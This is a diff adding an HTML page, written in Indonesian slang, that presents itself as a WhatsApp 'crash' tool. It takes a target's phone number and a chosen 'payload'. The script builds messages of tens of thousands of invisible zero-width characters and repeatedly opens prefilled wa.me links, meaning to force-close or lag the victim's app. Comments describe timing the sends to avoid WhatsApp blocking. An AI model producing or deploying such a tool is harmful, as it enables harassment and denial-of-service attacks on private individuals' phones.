@@ -1,0 +1,165 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>gojo maluku 😈💀🗿</title>
+  <style>
+    body {
+      margin: 0;
+      padding: 20px;
+      background: #0a0015;
+      color: #d0b0ff;
+      font-family: 'Courier New', monospace;
+      min-height: 100vh;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+    }
+    .container {
+      background: rgba(20,0,40,0.92);
+      padding: 35px;
+      border-radius: 18px;
+      border: 3px solid #9b5de5;
+      width: 100%;
+      max-width: 520px;
+      box-shadow: 0 0 40px #9b5de5, inset 0 0 15px #4b0082;
+    }
+    h1 {
+      text-align: center;
+      color: #c77dff;
+      text-shadow: 0 0 20px #9b5de5, 0 0 40px #4b0082;
+      margin-bottom: 25px;
+      font-size: 2.8em;
+    }
+    label {
+      display: block;
+      margin: 15px 0 8px;
+      color: #c77dff;
+      font-size: 1.3em;
+      text-shadow: 0 0 10px #9b5de5;
+    }
+    input, select {
+      width: 100%;
+      padding: 16px;
+      margin: 8px 0;
+      font-size: 1.2em;
+      background: #1a0033;
+      color: #e0bbff;
+      border: 2px solid #9b5de5;
+      border-radius: 10px;
+      box-sizing: border-box;
+      box-shadow: inset 0 0 10px #4b0082;
+    }
+    input::placeholder {
+      color: #b583ff;
+    }
+    button {
+      width: 100%;
+      padding: 18px;
+      margin-top: 20px;
+      font-size: 1.5em;
+      background: linear-gradient(135deg, #9b5de5, #7209b7);
+      color: #000;
+      border: none;
+      border-radius: 12px;
+      font-weight: bold;
+      cursor: pointer;
+      box-shadow: 0 0 25px #9b5de5;
+      transition: all 0.3s;
+    }
+    button:hover {
+      background: linear-gradient(135deg, #c77dff, #9b5de5);
+      box-shadow: 0 0 40px #c77dff;
+      transform: scale(1.03);
+    }
+    .status {
+      text-align: center;
+      margin-top: 25px;
+      font-size: 1.4em;
+      color: #c77dff;
+      text-shadow: 0 0 15px #9b5de5;
+    }
+  </style>
+</head>
+<body>
+
+<div class="container">
+  <h1>gojo maluku😈💀🗿</h1>
+  
+  <label>Target Number (62xxxxxxxxxx):</label>
+  <input type="text" id="target" placeholder="6281234567890" maxlength="15">
+
+  <label>😈Select payload♪💀</label>
+  <select id="payload">
+    <option value="forclose">Forclose</option>
+    <option value="invis">Crash invis</option>
+    <option value="easy">Delay easy</option>
+    <option value="hard">delay hard</option>
+    <option value="23">Delay 23😈</option>
+  </select>
+
+  <label>Spam Count (untuk stack forclose):</label>
+  <input type="number" id="spamcount" value="10" min="1" max="50" placeholder="Makin banyak makin lama">
+
+  <button onclick="crashWA()">SEND CRASH BGST 😈☠️</button>
+
+  <div class="status" id="status">Status: Siap ngecris kntl 🗿</div>
+</div>
+
+<script>
+  function crashWA() {
+    const targetInput = document.getElementById('target').value.trim();
+    const payloadType = document.getElementById('payload').value;
+    const spamCount = parseInt(document.getElementById('spamcount').value) || 1;
+    const status = document.getElementById('status');
+
+    const target = targetInput.replace(/\D/g, '');
+    if (!target.startsWith('62') || target.length < 11 || target.length > 15) {
+      status.innerHTML = "NO. TIDAK ADA KNTL 😹☠️";
+      status.style.color = "#ff4444";
+      return;
+    }
+
+    status.innerHTML = "NO. TARGET SUDAH TIADA, MARI DOAKAN WA NYA 😹💀🗿";
+    status.style.color = "#c77dff";
+
+    let exploit = "";
+    let effectiveRepeat = spamCount;
+
+    if (payloadType === "forclose") {
+      exploit = "\u200B".repeat(40000) + "\u2060".repeat(20000) + "FORCLOSE STACK ANJIR 😈";
+      // 19 detik base × spam count
+      status.innerHTML += `<br>Forclose stack: ${spamCount} × 19 detik = ${spamCount * 19} detik kntl`;
+    } else if (payloadType === "invis") {
+      exploit = "\u200B".repeat(120000) + "\u2060".repeat(50000) + "\uFEFF";
+      effectiveRepeat = Math.min(spamCount, 8); // max 8 biar ga blok
+    } else if (payloadType === "easy") {
+      exploit = "\u200B".repeat(25000) + "\u2060".repeat(10000) + "DELAY 5 DETIK";
+    } else if (payloadType === "hard") {
+      exploit = "\u200B".repeat(35000) + "\u2060".repeat(15000) + "LAG + DELETE SEND";
+    } else if (payloadType === "23") {
+      exploit = "\u200B".repeat(60000) + "\u2060".repeat(30000) + "FORCLOSE 4 HARI STACK";
+      effectiveRepeat = Math.min(spamCount, 5); // jangan terlalu banyak biar work
+    }
+
+    const waLink = `https://wa.me/\( {target}?text= \){encodeURIComponent(exploit)}`;
+
+    window.open(waLink, '_blank');
+
+    if (effectiveRepeat > 1) {
+      let count = 0;
+      const interval = setInterval(() => {
+        count++;
+        window.open(waLink, '_blank');
+        status.innerHTML = `Spam ke-\( {count}/ \){effectiveRepeat} dikirim 😈☠️<br>Durasi efektif: ${count * (payloadType === "forclose" ? 19 : 1)} detik`;
+        if (count >= effectiveRepeat) clearInterval(interval);
+      }, 1800); // delay antar spam biar ga langsung blok WA
+    } else {
+      status.innerHTML = "CRASH TERKIRIM BGST! 🔥💀🗿";
+    }
+  }
+</script>
+
+</body>
+</html>
